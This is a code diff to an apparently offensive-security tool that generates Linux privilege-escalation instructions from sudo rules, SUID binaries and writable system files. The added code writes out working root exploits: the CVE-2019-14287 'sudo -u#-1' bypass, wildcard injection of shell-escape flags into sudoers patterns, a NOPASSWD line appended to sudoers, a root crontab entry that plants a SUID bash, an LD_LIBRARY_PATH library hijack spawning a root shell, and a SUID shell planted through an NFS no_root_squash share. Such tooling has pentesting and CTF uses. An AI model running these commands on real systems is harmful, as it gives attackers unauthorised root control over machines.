@@ -264,14 +264,38 @@ const ARCHETYPE_RECIPES: Partial<Record<BinaryArchetype, ContextRecipes>> = {
 
 // --- Builders -----------------------------------------------------------------
 
+/** True when the run-as list is `ALL` minus root, e.g. `(ALL, !root)`. */
+export function isAllExceptRoot(runAs: string | undefined): boolean {
+  return /!\s*root\b/i.test(runAs ?? '');
+}
+
 function sudoPrefix(runAs: string | undefined): string {
-  const user = (runAs ?? '').replace(/[()]/g, '').split(':')[0].trim();
+  // `(ALL, !root)`: sudo before 1.8.28 treats user id -1 as root (CVE-2019-14287).
+  if (isAllExceptRoot(runAs)) return 'sudo -u#-1';
+  const user = (runAs ?? '').replace(/[()]/g, '').split(/[:,]/)[0].trim();
   if (!user || user.toLowerCase() === 'root' || user.toUpperCase() === 'ALL') return 'sudo';
   return `sudo -u ${user}`;
 }
 
 function fillWildcards(args: string): string {
   return args.replace(/\*/g, 'x');
+}
+
+/** The allowed command line for a sudo rule: full path plus its fixed arguments with wildcards filled. */
+export function allowedSudoCommandLine(fullPath: string, sudoArgs?: string): string {
+  const { quoted } = quotePosixPath(fullPath);
+  const args = sudoArgs?.trim();
+  return args ? `${quoted} ${fillWildcards(args)}` : quoted;
+}
+
+const PREFIX_MARK = '\u0000P\u0000';
+
+/** Flags a recipe adds after the program path, or null when the recipe needs setup before the program. */
+function recipeFlags(recipe: Recipe, target: string): string | null {
+  const cmd = recipe.cmd(PREFIX_MARK, target);
+  if (!cmd.startsWith(PREFIX_MARK)) return null;
+  const flags = cmd.slice(PREFIX_MARK.length).trim();
+  return flags || null;
 }
 
 function card(context: BinaryContext, label: string, command: string, howItWorks: string, fullPathWhy: string, needsPathWarning: boolean): EscalationCard {
@@ -301,23 +325,32 @@ function fixedArgsSudoCards(name: string, profile: BinaryAuditProfile | null, qu
   const filled = fillWildcards(args);
   const allowed = `${prefix} ${quoted} ${filled}`;
   const escape = IN_PROGRAM_ESCAPE[family] ?? (profile?.archetype === 'pager' ? IN_PROGRAM_ESCAPE.less : undefined);
+  const hasWildcard = args.includes('*');
+  const fillNote = hasWildcard ? ' Replace `x` with a real file that matches the pattern, or the program may just exit.' : '';
   const out: EscalationCard[] = [];
   if (escape) {
     out.push(card('sudo', `Open the allowed file, then escape to a shell`, allowed,
-      `The rule only allows \`${quoted} ${args}\`, so extra flags like \`-c\` are refused. Run the allowed command line exactly, then: ${escape}`,
+      `The rule only allows \`${quoted} ${args}\`, so extra flags like \`-c\` are refused. Run the allowed command line exactly, then: ${escape}${fillNote}`,
       `sudo matches the full path ${fullPath} and the argument pattern \`${args}\` exactly.`, needsWarning));
   } else {
     out.push(card('sudo', 'Run the exact allowed command line', allowed,
-      `The rule fixes the arguments to \`${args}\`. Look for what the program does with them (a file it reads, writes or executes) and whether you control that file.`,
+      `The rule fixes the arguments to \`${args}\`. Look for what the program does with them (a file it reads, writes or executes) and whether you control that file.${fillNote}`,
       `sudo matches the full path ${fullPath} and the argument pattern \`${args}\` exactly.`, needsWarning));
   }
-  if (args.includes('*')) {
+  if (hasWildcard) {
     const recipe = findRecipe(profile, name, 'sudo');
-    if (recipe) {
-      const injected = recipe.cmd(`${prefix} ${quoted} ${filled}`, '/etc/shadow');
-      out.push(card('sudo', 'Wildcard: append the escape flags', injected,
-        `A \`*\` in a sudoers rule also matches spaces, so extra arguments after the allowed file often still match. ${recipe.how}`,
-        `Keep the allowed prefix \`${quoted} ${filled}\` exactly as the rule writes it.`, needsWarning));
+    const flags = recipe ? recipeFlags(recipe, '/etc/shadow') : null;
+    if (recipe && flags) {
+      // `*` in sudoers also matches spaces. Put the flags inside the first `*` so the text after it still matches.
+      const star = args.indexOf('*');
+      const before = args.slice(0, star);
+      const after = args.slice(star + 1);
+      const injectedArgs = after.trim() === ''
+        ? `${fillWildcards(before)}x ${flags}`
+        : `${fillWildcards(before)}x ${flags} ${fillWildcards(before)}y${fillWildcards(after)}`;
+      out.push(card('sudo', 'Wildcard: slip the escape flags into the *', `${prefix} ${quoted} ${injectedArgs}`,
+        `A \`*\` in a sudoers rule also matches spaces, so the flags can sit inside the part the \`*\` covers while the rest of the pattern still matches. ${recipe.how}`,
+        `The full argument string must still match \`${args}\`.`, needsWarning));
     }
   }
   return out;
@@ -353,6 +386,9 @@ export function buildEscalationSteps(
     }
     if (out.length > 0 && opts.hasNoPasswd === false) {
       out[0] = { ...out[0], howItWorks: `${out[0].howItWorks} This rule has no NOPASSWD, so sudo asks for your user's password.` };
+    }
+    if (out.length > 0 && isAllExceptRoot(opts.runAs)) {
+      out[0] = { ...out[0], howItWorks: `${out[0].howItWorks} The rule excludes root, but sudo older than 1.8.28 runs \`-u#-1\` as root (check \`sudo -V\`).` };
     }
   } else if (context === 'suid') {
     const recipe = findRecipe(profile, name, 'suid');
@@ -403,14 +439,23 @@ export function buildSpecialEscalation(kind: SpecialEscalationKind, extra: { fil
     case 'writable-shadow':
       return [card('file-write', 'Replace root\'s password hash', 'openssl passwd -6 zerobox',
         'Copy the hash into root\'s line in /etc/shadow (second field), save, then `su root` with password `zerobox`.', 'Back up the original line first.', false)];
-    case 'writable-sudoers':
-      return [card('file-write', 'Grant yourself full sudo', 'echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers && sudo -i',
+    case 'writable-sudoers': {
+      const file = quotePosixPath(extra.filePath || '/etc/sudoers').quoted;
+      return [card('file-write', 'Grant yourself full sudo', `echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> ${file} && sudo -i`,
         'Adds a full NOPASSWD rule for your user.', 'A syntax error in sudoers breaks sudo: append one clean line.', false)];
+    }
     case 'writable-cron': {
-      const file = extra.filePath ? quotePosixPath(extra.filePath).quoted : '<writable root script>';
-      return [card('file-write', 'Make root\'s job drop a SUID shell',
-        `echo 'cp /bin/bash /tmp/zbbash; chmod +s /tmp/zbbash' >> ${file}`,
-        'Wait for the job to run (check the schedule), then run `/tmp/zbbash -p`.', 'Append to the exact file the root job executes.', false)];
+      const path = extra.filePath ?? '';
+      const file = path ? quotePosixPath(path).quoted : '<writable root script>';
+      const isCrontab = path === '/etc/crontab' || path.startsWith('/etc/cron.d/');
+      const line = isCrontab
+        ? `echo '* * * * * root cp /bin/bash /tmp/zbbash; chmod +s /tmp/zbbash' >> ${file}`
+        : `echo 'cp /bin/bash /tmp/zbbash; chmod +s /tmp/zbbash' >> ${file}`;
+      return [card('file-write', 'Make root\'s job drop a SUID shell', line,
+        isCrontab
+          ? 'Adds a crontab entry that runs as root every minute. Wait a minute, then run `/tmp/zbbash -p`.'
+          : 'Wait for the job to run (check the schedule), then run `/tmp/zbbash -p`.',
+        'Append to the exact file the root job reads or executes.', false)];
     }
     case 'ld-preload':
       return [card('shell', 'Preload a library into an allowed sudo command',
@@ -418,14 +463,19 @@ export function buildSpecialEscalation(kind: SpecialEscalationKind, extra: { fil
         'env_keep keeps LD_PRELOAD, so the library runs as root before the allowed command. Needs gcc (or compile on your machine and transfer).', 'Use any command sudo -l allows.', false)];
     case 'ld-library-path':
       return [card('shell', 'Hijack a library of an allowed sudo command',
-        `ldd ${allowed.split(' ')[0]} && printf '#include <stdlib.h>\\n#include <unistd.h>\\nstatic void h() __attribute__((constructor));\\nvoid h(){unsetenv("LD_LIBRARY_PATH");setresuid(0,0,0);system("/bin/sh -p");}\\n' > /tmp/zb.c && gcc -fPIC -shared -o /tmp/<libname.so.N> /tmp/zb.c && sudo LD_LIBRARY_PATH=/tmp ${allowed}`,
+        `ldd ${allowed.split(' ')[0]} && printf '#include <stdlib.h>\\n#include <unistd.h>\\nstatic void h() __attribute__((constructor));\\nvoid h(){unsetenv("LD_LIBRARY_PATH");setgid(0);setuid(0);system("/bin/sh -p");}\\n' > /tmp/zb.c && gcc -fPIC -shared -o /tmp/<libname.so.N> /tmp/zb.c && sudo LD_LIBRARY_PATH=/tmp ${allowed}`,
         'Pick a library name from the ldd output, build the file under that name in /tmp, then run the allowed command.', 'Use any command sudo -l allows.', false)];
     case 'sudo-all':
       return [card('sudo', 'Become root', 'sudo -i', 'The rule allows every command, so open a root shell directly.', 'sudo -i starts a root login shell.', false)];
     case 'nfs-no-root-squash':
-      return [card('file-write', 'Plant a SUID shell through the NFS share',
-        'showmount -e <target>  # on your machine, as root: mount -o rw <target>:<export> /mnt/zb && cp /bin/bash /mnt/zb/zbbash && chmod +s /mnt/zb/zbbash',
-        'Then on the target run `<export path>/zbbash -p`. Copy a bash that matches the target\'s libc if it fails.', 'no_root_squash keeps your root UID on files you write to the share.', false)];
+      return [
+        card('file-write', 'On your machine (as root): plant a SUID shell on the share',
+          'showmount -e <target> && mkdir -p /mnt/zb && mount -t nfs -o rw <target>:<export> /mnt/zb && cp /bin/bash /mnt/zb/zbbash && chmod +s /mnt/zb/zbbash',
+          'Replace <target> and <export> with the values from showmount. Copy a bash that matches the target\'s libc if it fails to run.',
+          'no_root_squash keeps your root UID on files you write to the share.', false),
+        card('shell', 'On the target: run the planted shell', '<export path on target>/zbbash -p',
+          '`-p` keeps the root effective UID from the SUID bit.', 'Use the export path as it appears on the target.', false),
+      ];
     default:
       return [];
   }
